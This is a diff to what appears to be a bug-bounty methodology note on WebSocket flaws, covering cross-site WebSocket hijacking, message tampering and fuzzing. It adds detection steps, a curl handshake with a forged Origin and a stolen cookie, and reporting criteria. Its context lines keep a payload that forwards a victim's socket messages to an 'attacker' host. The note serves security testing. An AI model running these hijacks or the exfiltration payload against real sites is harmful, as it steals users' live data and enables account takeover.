@@ -13,7 +13,14 @@ Intercept the WS traffic in Burp and treat each message like a request: tamper f
 ## Detection
 - CSWSH: look at the `Upgrade` handshake — if there's no unpredictable token and auth is cookie-only, host a page that opens `new WebSocket('wss://target/...')` from another origin; if it connects and receives data, it's vulnerable.
 - Check whether the server validates the `Origin` header on the handshake.
-- False positives: a handshake carrying a per-session token/nonce, or a server that rejects foreign `Origin`, is not CSWSH. Confirm your off-origin socket actually connects and returns authed data.
+
+- Does the login cookie travel? Look at `Set-Cookie`: Chrome sends a cookie without `SameSite=None; Secure` to another site only on a top-level GET, so not with a WebSocket. Without `None` CSWSH works only from a subdomain of the same site.
+- Find them: search the scripts for `new WebSocket`, `io(`, `signalr`, `/cable`. `/socket.io/?EIO=4&transport=polling` answers with a `sid`.
+- Rights per message: open it as a normal user and send the admin's message types (their names are in the scripts). Subscribe to a channel or room of your second account. Log out: does the open socket still get data?
+```
+curl -si --http1.1 -N -m 5 https://target/ws -H 'Connection: Upgrade' -H 'Upgrade: websocket' -H 'Sec-WebSocket-Version: 13' \
+  -H 'Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==' -H 'Origin: https://evil.test' -b "$COOKIE"
+```
 
 ## Payloads
 Message tampering (in Burp/wsrepl): inject into JSON fields:
@@ -32,7 +39,7 @@ ws.onmessage=e=>fetch('//attacker/?d='+btoa(e.data),{mode:'no-cors'});
 ```
 Fuzz messages through an HTTP proxy harness so sqlmap/ffuf work:
 ```
-python ws-harness.py -u "ws://t/endpoint" -m msg.txt   # [FUZZ] in msg.txt
+python ws-harness.py -u "ws://t/endpoint" -m msg.txt   # an HTTP front for sqlmap or ffuf
 ```
 
 ## Bypasses
@@ -41,7 +48,13 @@ python ws-harness.py -u "ws://t/endpoint" -m msg.txt   # [FUZZ] in msg.txt
 
 ## Escalation & Impact
 - CSWSH -> read the victim's real-time data / perform actions = ATO-grade. Message injection -> SQLi/XSS/IDOR with the usual impacts.
-- Demonstrate by exfiltrating one authed message cross-origin, or by a successful injected action.
+
+## Proof
+- CSWSH: your page on another site receives data of your second account in a real browser. Messages: that account's data, or its changed state.
+
+## Do not report
+- A 101 for a foreign Origin: only a lead. Many servers open the socket and then send nothing.
+- A handshake with a token that can't be guessed, or a login sent as the first message.
 
 ## Tools
 - Burp (WebSockets history, repeater), [wsrepl](https://github.com/doyensec/wsrepl), [websocket-turbo-intruder](https://github.com/PortSwigger/websocket-turbo-intruder), [socketsleuth](https://github.com/snyk/socketsleuth).
